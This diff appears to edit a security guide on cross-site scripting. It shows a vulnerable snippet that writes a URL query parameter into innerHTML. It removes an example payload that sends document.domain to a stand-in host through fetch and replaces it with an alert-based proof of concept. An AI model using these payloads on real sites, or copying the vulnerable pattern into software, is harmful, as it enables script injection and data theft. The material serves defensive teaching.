@@ -93,7 +93,7 @@ Follow stored values into previews, administrative pages, email, exports, and hy
 const q = new URLSearchParams(location.search).get('q');
 results.innerHTML = `<li>${q}</li>`;
 ```
-Exploit: `?q=<img src=x onerror=fetch('//x.tld/'+document.domain)>`
+Exploit: `?q=<img src=x onerror=alert(document.domain)>`
 
 ### Mutation XSS
 
